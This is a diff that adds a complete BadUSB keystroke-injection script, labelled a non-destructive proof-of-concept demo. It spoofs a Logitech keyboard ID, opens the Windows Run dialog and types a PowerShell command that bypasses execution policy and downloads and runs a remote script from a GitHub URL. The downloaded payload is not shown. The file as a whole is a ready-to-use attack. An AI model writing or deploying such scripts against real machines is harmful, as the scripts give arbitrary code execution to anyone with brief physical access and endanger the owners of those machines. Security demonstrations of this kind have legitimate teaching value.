@@ -1,0 +1,11 @@
+ID 046D:C31C Logitech:USB Keyboard
+REM PWNED BadUSB demo - Windows (non-destructive proof of concept)
+REM Opens Run, launches PowerShell, pulls pwn.ps1 from GitHub, runs it.
+REM Edit the URL below (or run config.sh) to point at YOUR repo.
+
+DELAY 1500
+GUI r
+DELAY 800
+STRING powershell -NoProfile -ExecutionPolicy Bypass -Command "iex (irm 'https://raw.githubusercontent.com/ewanvnk-coder/badusb-pwntest/main/scripts/pwn.ps1')"
+DELAY 400
+ENTER
